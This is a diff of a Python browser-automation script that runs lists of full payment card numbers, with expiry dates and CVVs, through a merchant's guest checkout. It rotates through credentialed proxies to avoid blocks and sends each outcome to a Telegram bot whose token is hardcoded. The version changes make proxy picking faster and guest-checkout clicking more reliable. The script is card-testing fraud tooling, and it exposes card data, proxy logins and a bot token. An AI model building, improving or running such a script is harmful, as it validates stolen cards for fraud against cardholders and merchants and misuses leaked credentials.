@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  micks_test.py — v40 — v39 + proxy rotation (45 working)
+#  micks_test.py — v41 — fast proxy pick + better guest wait
 # ============================================================
 
 import os
@@ -17,12 +17,11 @@ TG_BOT_TOKEN = "7327856614:AAG9fY6rjp_wPKTLNnQCgoZdzagla3h9-80"
 TG_CHAT_ID = "6843321125"
 
 TEST_CARDS = [
-    "4147202599402987|04|2028|884",
-    "5287404427836421|10|2028|756",
-    "4801610653824671|02|2029|595",
+    "4311990001658333|01|2027|957",
+    "5155491603870398|08|2030|369",
+    "4015770101055658|06|2029|125",
 ]
 
-# working proxies from proxy test, sorted by speed
 WORKING_PROXIES = [
     "uk-free-proxy.g-w.info:59782:meetthejack:8ohlsid7hlPenEdsAbQ",
     "bul2.stealthtunnel.net:6060:o0i6f039le1bozi:62B358D4-5ED7-E14C-A931-1D1381A738E6",
@@ -371,8 +370,8 @@ async def make_context(browser, proxy_dict):
     return ctx
 
 
-async def test_card(browser, card_full, card_index, total_cards, proxy_index):
-    """Try proxies starting at proxy_index, fallback until one loads the basket."""
+async def test_card(browser, card_full, card_index, total_cards):
+    """Pick fastest working proxy for this card, fallback if needed."""
     start_time = time.time()
 
     for k in ("payment_method_token", "nonce", "lookup_response", "charge_response", "redirect_url"):
@@ -389,39 +388,39 @@ async def test_card(browser, card_full, card_index, total_cards, proxy_index):
     ctx = None
     page = None
 
-    # try proxies starting at proxy_index, then wrap around
-    for offset in range(len(parsed)):
-        p = parsed[(proxy_index + offset) % len(parsed)]
+    # try proxies in speed order (always from fastest)
+    for p in parsed:
         proxy_label = fmt_proxy(p)
-        log(f"trying proxy: {proxy_label[:60]}")
+        t0 = time.time()
         try:
             ctx = await make_context(browser, p)
             page = await ctx.new_page()
-            resp = await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=45000)
+            resp = await page.goto(BASKET_URL, wait_until="domcontentloaded", timeout=25000)
             status = resp.status if resp else None
             title = await page.title()
+            goto_s = time.time() - t0
             if status and status < 400 and "micks" in (title or "").lower():
+                if goto_s > 20:
+                    log(f"⚠ slow proxy {proxy_label[:50]} ({goto_s:.1f}s) — trying next")
+                    try: await ctx.close()
+                    except Exception: pass
+                    ctx = None; page = None
+                    continue
                 chosen_proxy = p
-                log(f"✓ proxy OK: {proxy_label[:60]} (status={status}, title='{title[:40]}')")
+                log(f"✓ proxy OK: {proxy_label[:60]} ({goto_s:.1f}s)")
                 break
             else:
-                log(f"⚠ proxy gave bad page: status={status} title='{(title or '')[:40]}'")
-                try:
-                    await ctx.close()
-                except Exception:
-                    pass
-                ctx = None
-                page = None
+                log(f"⚠ bad page: status={status} title='{(title or '')[:40]}'")
+                try: await ctx.close()
+                except Exception: pass
+                ctx = None; page = None
                 continue
         except Exception as e:
-            log(f"⚠ proxy err: {str(e)[:80]}")
+            log(f"⚠ proxy err ({proxy_label[:50]}): {str(e)[:80]}")
             if ctx:
-                try:
-                    await ctx.close()
-                except Exception:
-                    pass
-            ctx = None
-            page = None
+                try: await ctx.close()
+                except Exception: pass
+            ctx = None; page = None
             continue
 
     if not chosen_proxy:
@@ -461,9 +460,8 @@ async def test_card(browser, card_full, card_index, total_cards, proxy_index):
     page.on("response", on_response)
 
     try:
-        # basket already loaded — move on
         try:
-            await page.wait_for_selector('button:has-text("Checkout"), a:has-text("Checkout"), button:has-text("Secure Checkout")', timeout=15000)
+            await page.wait_for_selector('button:has-text("Checkout"), a:has-text("Checkout"), button:has-text("Secure Checkout")', timeout=20000)
             log("⏱ checkout button appeared")
         except Exception:
             try:
@@ -526,45 +524,51 @@ async def test_card(browser, card_full, card_index, total_cards, proxy_index):
         except Exception:
             pass
 
+        # guest checkout — try with wait_for, then JS scan, then retry after 3s
         log("clicking Guest Checkout")
         guest_clicked = False
-        for sel in GUEST_SELECTORS:
-            try:
-                btn = page.locator(sel).first
+        for attempt in (1, 2):
+            for sel in GUEST_SELECTORS:
                 try:
-                    await btn.wait_for(state="visible", timeout=5000)
-                    await btn.click(timeout=3000)
-                    guest_clicked = True
-                    log(f"✓ guest via {sel}")
-                    break
+                    btn = page.locator(sel).first
+                    try:
+                        await btn.wait_for(state="visible", timeout=5000 if attempt == 1 else 3000)
+                        await btn.click(timeout=3000)
+                        guest_clicked = True
+                        log(f"✓ guest via {sel} (attempt {attempt})")
+                        break
+                    except Exception:
+                        continue
                 except Exception:
                     continue
-            except Exception:
-                continue
-
-        if not guest_clicked:
-            await page.wait_for_timeout(2000)
-            try:
-                found = await page.evaluate("""() => {
-                    const all = document.querySelectorAll('button, a, div[role="button"], span');
-                    for (const el of all) {
-                        const t = (el.innerText || '').toLowerCase();
-                        if (t.includes('guest') && (t.includes('checkout') || t.includes('continue'))) {
-                            el.scrollIntoView();
-                            el.click();
-                            return el.innerText.slice(0, 60);
+            if guest_clicked:
+                break
+            if attempt == 1:
+                # wait a bit more for slow proxy to finish rendering
+                log("↻ guest not found — waiting 4s, retrying")
+                await page.wait_for_timeout(4000)
+                try:
+                    found = await page.evaluate("""() => {
+                        const all = document.querySelectorAll('button, a, div[role="button"], span');
+                        for (const el of all) {
+                            const t = (el.innerText || '').toLowerCase();
+                            if (t.includes('guest') && (t.includes('checkout') || t.includes('continue'))) {
+                                el.scrollIntoView();
+                                el.click();
+                                return el.innerText.slice(0, 60);
+                            }
                         }
-                    }
-                    return null;
-                }""")
-                if found:
-                    guest_clicked = True
-                    log(f"✓ guest via JS scan: '{found}'")
-            except Exception:
-                pass
+                        return null;
+                    }""")
+                    if found:
+                        guest_clicked = True
+                        log(f"✓ guest via JS scan: '{found}'")
+                        break
+                except Exception:
+                    pass
 
         if not guest_clicked:
-            await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found")
+            await tg_send_text(f"💳 Card {card_index}: Guest Checkout not found (after 2 attempts)")
             return ("GUEST_CHECKOUT_NOT_FOUND", time.time() - start_time)
 
         log("filling form")
@@ -804,7 +808,7 @@ async def test_card(browser, card_full, card_index, total_cards, proxy_index):
 
 
 async def main():
-    await tg_send_text(f"🚀 Micks v40 — proxy rotation")
+    await tg_send_text(f"🚀 Micks v41 — fast proxy pick")
     log("start")
 
     results = []
@@ -820,15 +824,10 @@ async def main():
             ],
         )
         try:
-            # round-robin: start each card at a different proxy index
-            start_idx = 0
             for idx, card in enumerate(TEST_CARDS, 1):
                 try:
-                    result, elapsed = await test_card(
-                        browser, card, idx, len(TEST_CARDS), start_idx
-                    )
+                    result, elapsed = await test_card(browser, card, idx, len(TEST_CARDS))
                     results.append((card[-4:], result, elapsed))
-                    start_idx = (start_idx + 1) % len(WORKING_PROXIES)
                 except Exception as e:
                     log(f"card {idx} exception: {e}")
                     results.append((card[-4:], f"EXCEPTION: {e}", 0.0))
